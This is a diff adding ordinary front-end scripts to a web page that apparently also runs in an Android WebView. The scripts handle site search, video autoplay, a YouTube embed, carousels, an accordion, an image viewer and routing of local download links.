+      // Some Android keyboards emit both keydown and search/keyup-like actions.
+      // This guard prevents a single tap from advancing two highlighted matches.
+      const now = Date.now();
+      if (now - lastSearchAdvanceAt < 180) return;
+      lastSearchAdvanceAt = now;
+
+      advanceSearchOrRun(siteSearch.value);
+    }
+
+    siteSearch.addEventListener("input", (event) => {
+      runSearch(event.target.value.trim());
+    });
+
+    siteSearch.addEventListener("keydown", (event) => {
+      if (event.key === "Enter") {
+        handleSearchEnter(event);
+      } else if (event.key === "ArrowLeft" || event.key === "ArrowUp") {
+        event.preventDefault();
+        moveSearchMatch(-1);
+      } else if (event.key === "ArrowRight" || event.key === "ArrowDown") {
+        event.preventDefault();
+        moveSearchMatch(1);
+      }
+    });
+
+    siteSearch.addEventListener("search", handleSearchEnter);
+
+    document.addEventListener("keydown", (event) => {
+      if (event.target === siteSearch || !searchMatches.length) return;
+
+      if (event.key === "ArrowLeft" || event.key === "ArrowUp") {
+        event.preventDefault();
+        moveSearchMatch(-1);
+      } else if (event.key === "ArrowRight" || event.key === "ArrowDown") {
+        event.preventDefault();
+        moveSearchMatch(1);
+      }
+    });
+
+    function startHeroVideo() {
+      const playAttempt = heroVideo.play();
+      if (playAttempt?.catch) {
+        playAttempt.catch(() => {
+          heroVideo.setAttribute("data-autoplay-blocked", "true");
+        });
+      }
+    }
+
+    if (heroVideo.readyState >= 2) {
+      startHeroVideo();
+    } else {
+      heroVideo.addEventListener("loadeddata", startHeroVideo, { once: true });
+    }
+
+    heroVideo.addEventListener("error", () => {
+      heroVideo.setAttribute("data-load-error", "true");
+    });
+
+    videoAudio.addEventListener("click", () => {
+      heroVideo.muted = !heroVideo.muted;
+      videoAudio.classList.toggle("unmuted", !heroVideo.muted);
+      videoAudio.setAttribute("aria-label", heroVideo.muted ? "Unmute video" : "Mute video");
+      startHeroVideo();
+    });
+
+
+    function loadYouTubeEmbed() {
+      const preview = document.getElementById("ytPreview");
+      if (!preview) return;
+
+      const iframe = document.createElement("iframe");
+      iframe.className = "yt-preview";
+      iframe.src = "https://www.youtube.com/embed/LsxqW9xU-u4?autoplay=1&rel=0&playsinline=1";
+      iframe.title = "YouTube video";
+      iframe.loading = "eager";
+      iframe.referrerPolicy = "strict-origin-when-cross-origin";
+      iframe.allow = "accelerometer; autoplay; clipboard-write; encrypted-media; gyroscope; picture-in-picture; web-share";
+      iframe.allowFullscreen = true;
+      preview.replaceWith(iframe);
+    }
+
+    window.loadYouTubeEmbed = loadYouTubeEmbed;
+
+    document.getElementById("ytPreview")?.addEventListener("click", (event) => {
+      event.preventDefault();
+      event.stopPropagation();
+      loadYouTubeEmbed();
+    });
+
+    function setupCarousel(containerId, prevId, nextId, fragments = []) {
+      const carouselContainer = document.getElementById(containerId);
+      const prevBtn = document.getElementById(prevId);
+      const nextBtn = document.getElementById(nextId);
+
+      if (!carouselContainer || !prevBtn || !nextBtn) return;
+
+      let currentIndex = 0;
+      const existingFragments = Array.from(carouselContainer.querySelectorAll(".text-slide"))
+        .map((slide) => slide.innerHTML);
+      const slideFragments = fragments.length ? fragments : existingFragments;
+
+      if (!slideFragments.length) return;
+
+      carouselContainer.innerHTML = "";
+      slideFragments.forEach((html, index) => {
+        const slide = document.createElement("div");
+        slide.className = "text-slide";
+        slide.innerHTML = html;
+        if (index === 0) slide.classList.add("active");
+        carouselContainer.appendChild(slide);
+      });
+
+      function goToSlide(newIndex) {
+        const slides = carouselContainer.querySelectorAll(".text-slide");
+        if (newIndex === currentIndex || newIndex < 0 || newIndex >= slideFragments.length) return;
+
+        slides[currentIndex].classList.add("exit-up");
+        slides[currentIndex].classList.remove("active");
+        setTimeout(() => slides[currentIndex]?.classList.remove("exit-up"), 500);
+        setTimeout(() => slides[newIndex]?.classList.add("active"), 80);
+        currentIndex = newIndex;
+      }
+
+      prevBtn.addEventListener("click", () => {
+        goToSlide(currentIndex - 1 < 0 ? slideFragments.length - 1 : currentIndex - 1);
+      });
+
+      nextBtn.addEventListener("click", () => {
+        goToSlide((currentIndex + 1) % slideFragments.length);
+      });
+    }
+
+    setupCarousel("textCarouselDown", "prevBtnDown", "nextBtnDown");
+
+    setupCarousel("textCarouselHydra", "prevBtnHydra", "nextBtnHydra", [
+      "Based in <a href='https://github.com/hydralauncher' target='_self' rel='noopener' style='color:#00e4a5;'>https://github.com/hydralauncher</a>",
+      "This is the first Android assembly of the desktop Hydra app v3.9.5.",
+      "It keeps the React renderer and replaces Electron IPC with an Android/WebView bridge."
+    ]);
+
+    function showHashPanel() {
+      const hashPanel = location.hash.slice(1);
+      if (hashPanel && document.getElementById(hashPanel)?.classList.contains("panel")) {
+        showTab(hashPanel);
+      } else {
+        showTab("releases");
+      }
+    }
+
+    showHashPanel();
+
+    window.addEventListener("hashchange", showHashPanel);
+
+    // Back to top button logic. The button lives outside the tab panels, so it
+    // remains available in Releases, Piracy and Flix.
+    const backToTopBtn = document.getElementById("backToTop");
+
+    function getPageScrollTop() {
+      return window.pageYOffset || document.documentElement.scrollTop || document.body.scrollTop || 0;
+    }
+
+    function updateBackToTopVisibility() {
+      if (!backToTopBtn) return;
+      backToTopBtn.classList.toggle("is-visible", getPageScrollTop() > 320);
+    }
+
+    window.addEventListener("scroll", updateBackToTopVisibility, { passive: true });
+    window.addEventListener("resize", updateBackToTopVisibility);
+    window.addEventListener("orientationchange", updateBackToTopVisibility);
+
+    backToTopBtn?.addEventListener("click", () => {
+      window.scrollTo({ top: 0, left: 0, behavior: "smooth" });
+      setTimeout(updateBackToTopVisibility, 350);
+    });
+
+    updateBackToTopVisibility();
+
+    // Local photos are handled by the in-page viewer below.
+    // The YouTube thumbnail keeps only its existing playback handler.
+  </script>
+<script>
+(function () {
+  "use strict";
+
+  function ready(fn) {
+    if (document.readyState === "loading") {
+      document.addEventListener("DOMContentLoaded", fn, { once: true });
+    } else {
+      fn();
+    }
+  }
+
+  function hasClass(el, className) {
+    return !!(el && el.classList && el.classList.contains(className));
+  }
+
+  function closestByClass(el, className, stopAt) {
+    while (el && el !== document) {
+      if (hasClass(el, className)) return el;
+      if (stopAt && el === stopAt) break;
+      el = el.parentNode;
+    }
+    return null;
+  }
+
+  function directChildByClass(parent, className) {
+    if (!parent || !parent.children) return null;
+    for (var i = 0; i < parent.children.length; i += 1) {
+      if (hasClass(parent.children[i], className)) return parent.children[i];
+    }
+    return null;
+  }
+
+  function getAccordion() {
+    return document.getElementById("fxc-piracy-accordion");
+  }
+
+  function getBlocks(root) {
+    var out = [];
+    if (!root || !root.children) return out;
+    for (var i = 0; i < root.children.length; i += 1) {
+      if (hasClass(root.children[i], "fxc-acc-block")) out.push(root.children[i]);
+    }
+    return out;
+  }
+
+  function setOpen(block, open) {
+    if (!block) return;
+
+    var header = directChildByClass(block, "fxc-acc-header");
+    var content = directChildByClass(block, "fxc-acc-content");
+    if (!content) return;
+
+    block.classList.toggle("is-open", !!open);
+    if (header) header.setAttribute("aria-expanded", open ? "true" : "false");
+    content.hidden = !open;
+    content.setAttribute("aria-hidden", open ? "false" : "true");
+    content.style.setProperty("display", open ? "grid" : "none", "important");
+    content.style.setProperty("contain", "none", "important");
+    content.style.setProperty("pointer-events", open ? "auto" : "none", "important");
+    content.style.setProperty("visibility", open ? "visible" : "hidden", "important");
+    content.style.setProperty("opacity", open ? "1" : "0", "important");
+  }
+
+  function unlockUI() {}
+
+
+  ready(function () {
+    var root = getAccordion();
+    if (!root) return;
+
+    var blocks = getBlocks(root);
+
+    // Keep the markup state, then let each final block open and close independently.
+    blocks.forEach(function (block) {
+      setOpen(block, hasClass(block, "is-open"));
+    });
+
+    // Capture prevents older accordion handlers from overriding this final state.
+    document.addEventListener("click", function (event) {
+      var target = event.target;
+      if (!target) return;
+
+      if (closestByClass(target, "header-tab")) {
+        unlockUI();
+      }
+
+      var control = closestByClass(target, "fxc-acc-header", root) || closestByClass(target, "fxc-acc-collapse", root);
+      if (!control || !root.contains(control)) return;
+
+      var block = closestByClass(control, "fxc-acc-block", root);
+      if (!block) return;
+
+      unlockUI();
+      event.preventDefault();
+      event.stopPropagation();
+      if (event.stopImmediatePropagation) event.stopImmediatePropagation();
+
+      if (hasClass(control, "fxc-acc-collapse")) {
+        setOpen(block, false);
+        return;
+      }
+
+      var content = directChildByClass(block, "fxc-acc-content");
+      var closed = !hasClass(block, "is-open") || !content || content.style.display === "none";
+
+      setOpen(block, closed);
+    }, true);
+
+    document.addEventListener("keydown", function (event) {
+      if (event.key === "Escape" || event.key === "Esc") unlockUI();
+    }, true);
+  });
+})();
+</script>
+
+
+<script>
+(function () {
+  'use strict';
+  function ready() {
+    const carousel = document.getElementById('lastOfUsPhotoCarousel');
+    if (carousel) {
+      const viewport = carousel.querySelector('.tlou-carousel-viewport');
+      const slides = [...carousel.querySelectorAll('.tlou-carousel-slide')];
+      const dotsArea = carousel.querySelector('.tlou-carousel-dots');
+      const counter = carousel.querySelector('.tlou-carousel-counter');
+      const prevButton = carousel.querySelector('.tlou-carousel-arrow-prev');
+      const nextButton = carousel.querySelector('.tlou-carousel-arrow-next');
+      let currentPage = 0;
+      let ticker = null;
+      const getVisible = () => window.matchMedia('(max-width: 560px)').matches ? 1 : (window.matchMedia('(max-width: 900px)').matches ? 3 : 5);
+      const getPageCount = () => Math.ceil(slides.length / getVisible());
+      const maxPage = () => Math.max(0, getPageCount() - 1);
+
+      function pageScrollLeft(page) {
+        const index = Math.min(page * getVisible(), Math.max(0, slides.length - getVisible()));
+        return slides[index].offsetLeft - slides[0].offsetLeft;
+      }
+      function renderState() {
+        currentPage = Math.min(currentPage, maxPage());
+        [...dotsArea.children].forEach((dot, index) => {
+          dot.setAttribute('aria-current', index === currentPage ? 'true' : 'false');
+          dot.setAttribute('aria-label', 'Página ' + (index + 1) + ' de ' + getPageCount());
+        });
+        prevButton.disabled = currentPage === 0;
+        nextButton.disabled = currentPage >= maxPage();
+        counter.textContent = (Math.min(currentPage * getVisible() + 1, slides.length)) + ' / ' + slides.length;
+      }
+      function goToPage(page, instant = false) {
+        currentPage = Math.max(0, Math.min(page, maxPage()));
+        viewport.scrollTo({left:pageScrollLeft(currentPage),behavior: instant ? 'instant' : 'smooth'});
+        renderState();
+      }
+      function createDots() {
+        dotsArea.replaceChildren();
+        for (let i=0;i<getPageCount();i++) {
+          const dot = document.createElement('button');
+          dot.type='button'; dot.className='tlou-carousel-dot';
+          dot.addEventListener('click', () => {goToPage(i); restartTimer();});
+          dotsArea.append(dot);
+        }
+        renderState();
+      }
+      function nearestPage() {
+        let nearest = 0, best = Infinity;
+        for (let p=0; p<getPageCount(); p++) {
+          const delta = Math.abs(viewport.scrollLeft-pageScrollLeft(p));
+          if (delta < best) {best=delta;nearest=p;}
+        }
+        return nearest;
+      }
+      function autoAllowed() {return !window.matchMedia('(prefers-reduced-motion: reduce), (hover: none), (pointer: coarse), (max-width: 680px)').matches && !document.hidden;}
+      function stopTimer() { if (ticker !== null) {clearInterval(ticker); ticker=null;} }
+      function startTimer() {
+        stopTimer();
+        if (!autoAllowed()) return;
+        ticker = window.setInterval(() => {
+          if (!carousel.closest('.panel.active') || document.body.classList.contains('fxc-image-open') || carousel.querySelector('.is-touch-preview')) return;
+          goToPage(currentPage >= maxPage() ? 0 : currentPage+1);
+        }, 6500);
+      }
+      function restartTimer() {startTimer();}
+      prevButton.addEventListener('click', () => {goToPage(currentPage-1); restartTimer();});
+      nextButton.addEventListener('click', () => {goToPage(currentPage+1); restartTimer();});
+      carousel.addEventListener('mouseenter', stopTimer);
+      carousel.addEventListener('mouseleave', startTimer);
+      carousel.addEventListener('focusin', stopTimer);
+      carousel.addEventListener('focusout', e => {if(!carousel.contains(e.relatedTarget)) startTimer();});
+      carousel.addEventListener('keydown', e => {
+        if (e.key==='ArrowLeft' || e.key==='ArrowRight') {
+          e.preventDefault(); goToPage(currentPage+(e.key==='ArrowRight'?1:-1)); restartTimer();
+        }
+      });
+      let scrollWait;
+      viewport.addEventListener('scroll', () => {
+        window.clearTimeout(scrollWait);
+        scrollWait=window.setTimeout(() => {currentPage=nearestPage(); renderState();},140);
+      }, {passive:true});
+      let lastVisible=getVisible();
+      window.addEventListener('resize', () => {
+        if (lastVisible!==getVisible()) {
+          lastVisible=getVisible(); createDots(); goToPage(currentPage,true);
+        }
+      });
+      document.addEventListener('visibilitychange', () => {document.hidden ? stopTimer() : startTimer();});
+      createDots(); goToPage(0,true); startTimer();
+    }
+
+    // Autoplay fiable del clip lateral, con controles manuales como alternativa.
+    const vikings = document.getElementById('theVikingsVideo');
+    if (vikings) {
+      vikings.muted=true;
+      vikings.loop=true;
+      vikings.autoplay=true;
+      vikings.playsInline=true;
+      const play = () => {const p=vikings.play(); if (p && p.catch) p.catch(() => {});};
+      if (vikings.readyState >= 2) play();
+      else vikings.addEventListener('canplay', play, {once:true});
+      document.addEventListener('visibilitychange', () => {if (!document.hidden && vikings.paused) play();});
+    }
+  }
+  if (document.readyState==='loading') document.addEventListener('DOMContentLoaded',ready);
+  else ready();
+})();
+</script>
+
+<div id="fxcImageViewer" role="dialog" aria-modal="true" aria-label="Full-size image" hidden>
+  <div class="fxc-viewer-toolbar"><button type="button" id="fxcImageClose" aria-label="Close image">&#10005;</button></div>
+  <div class="fxc-viewer-content is-fit" id="fxcImageContent"><img id="fxcFullImage" alt=""/></div>
+</div>
+<script>
+(function () {
+  'use strict';
+  const viewer = document.getElementById('fxcImageViewer');
+  const content = document.getElementById('fxcImageContent');
+  const image = document.getElementById('fxcFullImage');
+  const closeButton = document.getElementById('fxcImageClose');
+  let pending = null, returnFocus = null, historyOwned = false, previousFocus = null;
+  const localImage = /\.(?:jpe?g|png|gif|webp|bmp|svg)$/i;
+  function isLocalImage(href) {
+    return typeof href === 'string' && !/^(?:[a-z][a-z0-9+.-]*:|\/\/|#)/i.test(href) && localImage.test(href.split(/[?#]/)[0]);
+  }
+  function cancelPreview() {
+    if (!pending) return;
+    clearTimeout(pending.timer);
+    pending.link.classList.remove('is-touch-preview');
+    pending = null;
+  }
+  function showImage(data) {
+    cancelPreview();
+    if (viewer.hidden) previousFocus = document.activeElement;
+    image.alt = data.alt || '';
+    image.src = data.src;
+    content.classList.add('is-fit');
+    viewer.hidden = false;
+    document.body.classList.add('fxc-image-open');
+    closeButton.focus({preventScroll: true});
+  }
+  function hideImage() {
+    cancelPreview();
+    if (viewer.hidden) return;
+    viewer.hidden = true;
+    image.removeAttribute('src');
+    document.body.classList.remove('fxc-image-open');
+    const focus = returnFocus || previousFocus;
+    returnFocus = previousFocus = null;
+    if (focus && focus.isConnected) focus.focus({preventScroll: true});
+  }
+  function openImage(link, src, alt) {
+    returnFocus = link;
+    const data = {src: src, alt: alt};
+    historyOwned = false;
+    try {
+      // Same document, with a history entry Android WebView can go back from.
+      history.pushState(Object.assign({}, history.state || {}, {fxcImage: data}), '', location.href);
+      historyOwned = true;
+    } catch (error) { /* Close button still works if history is disabled. */ }
+    showImage(data);
+  }
+  function closeImage() {
+    if (viewer.hidden) return;
+    const goBack = historyOwned && history.state && history.state.fxcImage;
+    historyOwned = false;
+    hideImage();
+    if (goBack) history.back();
+  }
+  document.addEventListener('click', function (e) {
+    if (e.defaultPrevented || e.button !== 0 || e.ctrlKey || e.metaKey || e.shiftKey || e.altKey) return;
+    const link = e.target.closest('a[href]');
+    if (!link || !link.querySelector('img') || !isLocalImage(link.getAttribute('href'))) return;
+    e.preventDefault();
+    cancelPreview();
+    const src = link.getAttribute('href');
+    const alt = link.querySelector('img').alt || '';
+    const touch = window.matchMedia('(hover: none), (pointer: coarse), (max-width: 680px)').matches;
+    if (touch && link.closest('#lastOfUsPhotoCarousel')) {
+      link.classList.add('is-touch-preview');
+      pending = {link: link, timer: setTimeout(function () {
+        if (link.closest('.panel.active') && !document.hidden) openImage(link, src, alt);
+        else cancelPreview();
+      }, 350)};
+    } else openImage(link, src, alt);
+  });
+  closeButton.addEventListener('click', closeImage);
+  image.addEventListener('click', function () { content.classList.toggle('is-fit'); });
+  document.addEventListener('keydown', function (e) {
+    if (e.key === 'Escape' && (!viewer.hidden || pending)) {
+      e.preventDefault();
+      if (!viewer.hidden) closeImage(); else cancelPreview();
+    }
+  });
+  window.addEventListener('popstate', function (e) {
+    cancelPreview();
+    if (e.state && e.state.fxcImage && isLocalImage(e.state.fxcImage.src)) {
+      historyOwned = true;
+      showImage(e.state.fxcImage);
+    } else {
+      historyOwned = false;
+      hideImage();
+    }
+  });
+  window.addEventListener('hashchange', cancelPreview);
+  window.addEventListener('pagehide', cancelPreview);
+  document.addEventListener('visibilitychange', function () { if (document.hidden) cancelPreview(); });
+  if (history.state && history.state.fxcImage && isLocalImage(history.state.fxcImage.src)) {
+    historyOwned = true;
+    showImage(history.state.fxcImage);
+  }
+})();
+</script>
+
+<script>
+// In the Android WebView, route local download links to the native asset copier.
+// Keep regular browser downloads and all remote links unchanged.
+(function () {
+  if (location.protocol !== 'https:' || location.hostname !== 'com.elvikingos.app' ||
+      location.pathname !== '/assets/softfxc/index.html') return;
+  window.addEventListener('click', function (event) {
+    if (event.defaultPrevented || event.button !== 0 || event.ctrlKey ||
+        event.metaKey || event.shiftKey || event.altKey) return;
+    const link = event.target.closest('a[href][download]');
+    if (!link) return;
+    const url = new URL(link.href, location.href);
+    if (url.origin !== location.origin || !url.pathname.startsWith('/assets/softfxc/')) return;
+    event.preventDefault();
+    event.stopPropagation();
+    url.searchParams.set('__softfxc_download', '1');
+    location.assign(url.href);
+  }, true);
+})();
+</script>
+
+</body>
+</html>
